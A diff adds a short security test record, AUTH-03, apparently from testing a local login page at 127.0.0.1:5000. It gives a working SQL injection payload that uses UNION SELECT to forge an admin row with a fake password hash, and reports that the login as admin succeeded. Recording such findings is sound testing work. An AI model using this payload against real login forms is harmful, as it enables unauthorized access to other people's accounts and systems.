@@ -1,0 +1,8 @@
+AUTH-03 - SQL Injection on /login
+Tested: 2026-12-12T20:02:36.282738
+Target: http://127.0.0.1:5000/login
+
+Payload: ' UNION SELECT 1,'admin','a@a.com','pbkdf2:md5:1$h$2821f04b1ab9e0764bf6b50de9df600c','admin' --
+Status: 200
+Logged in as admin via injection: True
+Shows invalid credentials message: False
